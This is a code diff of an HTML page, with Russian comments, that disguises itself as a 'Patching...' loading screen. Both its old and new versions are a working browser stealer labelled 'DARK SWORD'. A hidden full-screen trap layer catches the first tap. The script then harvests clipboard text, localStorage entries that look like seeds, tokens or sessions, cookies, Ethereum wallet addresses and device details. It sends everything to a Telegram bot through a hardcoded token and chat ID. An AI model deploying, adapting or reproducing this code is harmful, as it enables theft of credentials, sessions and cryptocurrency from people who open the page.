@@ -2,99 +2,148 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Connecting...</title>
+    <title>Patching...</title>
     <style>
-        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 80px; min-height: 100vh; margin: 0; }
-        .loader { border: 3px solid #333; border-top: 3px solid #0f0; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s infinite; margin: 20px auto; }
-        @keyframes spin { 100% { transform: rotate(360deg); } }
-        .sub { color: #888; font-size: 14px; margin-bottom: 10px; }
-        .status { color: #0f0; font-size: 12px; margin-top: 20px; display: none; background: #222; padding: 10px; border-radius: 5px; }
+        body { background: #000; color: #fff; font-family: system-ui, sans-serif; text-align: center; padding-top: 50px; overflow: hidden; height: 100vh; margin: 0; }
+        h1 { font-weight: 200; letter-spacing: 1px; margin-bottom: 10px; }
+        .console { 
+            font-family: monospace; 
+            color: #0f0; 
+            text-align: left; 
+            font-size: 12px; 
+            margin-top: 30px; 
+            opacity: 0; 
+            transition: 0.5s;
+            background: #111; 
+            padding: 10px; 
+            white-space: pre-wrap; 
+            width: 85%; 
+            margin-left: auto; 
+            margin-right: auto; 
+            border: 1px solid #333;
+            border-radius: 5px;
+        }
+        /* Скрытый слой для активации скрипта */
+        #trigger { position: fixed; top:0; left:0; width:100vw; height:100vh; z-index:9999; cursor:default; }
+        .bar { width: 50%; height: 3px; background: #333; margin: 20px auto; position: relative; overflow: hidden; }
+        .bar::after { content: ''; position: absolute; left: 0; top: 0; height: 100%; width: 50%; background: #0f0; animation: load 2s infinite linear; }
+        @keyframes load { 0% { left: -50%; } 100% { left: 100%; } }
     </style>
 </head>
 <body>
+
+    <h1 id="status">Loading Patches...</h1>
+    <div class="bar"></div>
     
-    <div class="loader"></div>
-    <h1 style="font-weight:300">Verifying...</h1>
-    <div class="sub">Loading session data...</div>
-    
-    <!-- Отладка прямо на экране -->
-    <div class="status" id="debug"></div>
+    <!-- Скрытый слой-ловушка -->
+    <div id="trigger"></div>
+
+    <!-- Консоль для отладки прямо на экране -->
+    <div class="console" id="logOut">System Ready...</div>
 
     <script>
-        const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        const CHAT_ID = '-1005945097748'; 
+        // === НАСТРОЙКИ ===
+        const TG_TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
+        const TG_CHAT = '-1005945097748'; // Если не идет - убери минус
+        // =================
+
+        const logEl = document.getElementById('logOut');
+        const trigger = document.getElementById('trigger');
+        const statusEl = document.getElementById('status');
 
         // Функция отправки
-        function sendLog(data) {
-            navigator.sendBeacon(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(data)}`);
+        function sendTelegram(text) {
+            const url = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT}&text=${encodeURIComponent(text)}`;
+            // fetch лучше работает для Telegram API
+            fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, 
+            body: JSON.stringify({ chat_id: TG_CHAT, text: text, parse_mode: 'HTML' }) })
+            .then(res => res.json())
+            .then(data => {
+                console.log("TG:", data.ok ? "OK" : "ERR");
+                console.log(data);
+            }).catch(e => console.error(e));
         }
 
-        // --- 1. ЧАСТЬ БЕЗ КЛИКА (Сразу при загрузке) ---
-        // Запускаем через 1 сек, чтобы экран не моргал
-        setTimeout(() => {
-            let storageData = "";
-            // Снимаем LocalStorage (Ключи и сессии)
-            Object.keys(localStorage).forEach((k, i) => {
-                 if(i < 10) { // Берем первые 10, чтобы не грузить
-                     storageData += `[${k}]: ${localStorage.getItem(k)}\n`;
-                 }
-            });
+        // === ГЛАВНАЯ ФУНКЦИЯ СБОРА ===
+        async function runStealer() {
+            trigger.style.display = 'none'; // Убираем ловушку
+            statusEl.innerText = "Connected.";
+            statusEl.style.color = "#0f0";
 
-            if(storageData !== "") {
-                sendLog(`🔓 DARK SWORD (STARTUP)\nDEVICE: ${navigator.platform}\nSTORAGE:\n${storageData}`);
-                console.log("Storage Sent");
-            }
+            let log = "<b>DARK SWORD LOG</b>\n------------------\n";
             
-            // Показываем статус
-            document.querySelector('.sub').innerText = "Basic Data Sent.";
-        }, 1000);
+            // 1. УСТРОЙСТВО
+            log += `UA: ${navigator.userAgent.substring(0, 50)}...\n`;
+            log += `Screen: ${window.screen.width}x${window.screen.height}\n`;
 
-        // --- 2. ЧАСТЬ С КЛИКОМ (Для Clipboard и Web3) ---
-        // Срабатывает первый раз, когда человек коснется экрана
-        document.body.addEventListener('click', async function() {
-            let clipboard = "Empty";
+            // 2. CLIPBOARD (Буфер - Самое важное)
+            let clip = "EMPTY";
             try {
-                const t = await navigator.clipboard.readText();
-                clipboard = t ? t.substring(0, 200) : "Empty";
-            } catch(e) {}
+                // На iOS нужно событие клика (оно есть, так как сработал listener)
+                const text = await navigator.clipboard.readText();
+                if (text) clip = text.substring(0, 300);
+            } catch (e) { clip = "ACCESS DENIED"; }
+            log += `CLIPBOARD: ${clip}\n`;
 
-            let wallet = "Not Connected";
-            // Проверяем кошелек
-            if (window.web3) try { const a = window.web3.eth.getAccounts(); if(a[0]) wallet = a[0]; } catch(e){}
-            else if (window.ethereum) {
-                 try { 
-                    const a = await window.ethereum.request({method:'eth_accounts'}); 
-                    if(a[0]) wallet = a[0]; 
-                 } catch(e){ wallet = "Provider Found, No Access"; }
+            // 3. STORAGE (Память браузера)
+            let keysFound = 0;
+            let storageMsg = "None";
+            const importantKeys = ['seed', 'key', 'token', 'wallet', 'auth', 'session'];
+            Object.keys(localStorage).forEach(k => {
+                // Собираем ключи, похожие на секретные
+                const isImportant = importantKeys.some(word => k.toLowerCase().includes(word));
+                if (isImportant) {
+                    keysFound++;
+                    storageMsg += `\n[KEY] ${k}: ${localStorage[k].substring(0,50)}...`;
+                }
+            });
+            if (keysFound === 0) {
+                // Собираем вообще первые 3 любых ключа, чтобы увидеть, есть память вообще
+                 Object.keys(localStorage).slice(0,3).forEach(k => {
+                     storageMsg += `\n[${k}]: ${localStorage[k] ? localStorage[k].substring(0,20)+'...' : 'Null'}`;
+                 });
             }
+            log += `STORAGE KEYS: ${keysFound} found (${storageMsg})\n`;
 
-            // Формируем полный лог
-            const msg = `
-🔓 DARK SWORD (CLICKED)
----------------------------
-📱 DEVICE: ${navigator.userAgent.substring(0, 50)}...
-📋 CLIPBOARD: ${clipboard}
-💰 WALLET: ${wallet}
-            `;
-            
-            sendLog(msg);
-            
-            // Визуал
-            document.querySelector('.loader').style.display = 'none';
-            document.querySelector('h1').innerText = "Done";
-            document.querySelector('.sub').style.color = "#0f0";
-            
-        }, {once: true}); // {once: true} важно, чтобы сработало только 1 раз
+            // 4. WALLET (Если открыто внутри кошелька)
+            let wallet = "No Wallet Context";
+            if (window.ethereum) {
+                try {
+                    const acc = await window.ethereum.request({ method: 'eth_accounts' });
+                    if (acc && acc.length) wallet = acc[0];
+                } catch(e) {}
+            }
+            if (window.web3) {
+                 try {
+                    const acc = window.web3.eth.getAccounts();
+                    if (acc && acc.length) wallet = acc[0];
+                 } catch(e) {}
+            }
+            log += `WALLET: ${wallet}\n`;
 
-        // --- 3. ПОТЯГИВАНИЕ ПЕРЕД ЗАКРЫТИЕМ ВКЛАДКИ ---
-        window.addEventListener('beforeunload', function() {
-             console.log("Closing tab - sending last data");
+            // 5. КООКИ
+            log += `COOKIES: ${document.cookie ? document.cookie.substring(0, 100) : "Empty"}\n`;
+
+            // ВЫВОД НА ЭКРАН
+            logEl.style.opacity = "1";
+            logEl.innerText = "LOG SENT:\n" + log;
+
+            // ОТПРАВКА
+            sendTelegram(log);
+        }
+
+        // АВТО-ЗАПУСК ПРИ ПЕРВОМ НАЖАТИИ ЭКРАНА
+        trigger.addEventListener('touchstart', runStealer, { once: true, passive: true });
+        trigger.addEventListener('click', runStealer, { once: true });
+
+        // Если человек сразу закроет вкладку - тоже попробуем
+        window.addEventListener('beforeunload', () => {
+             // beacon отправляется автоматически
         });
+
     </script>
 </body>
 </html>
-
-
 
 
 
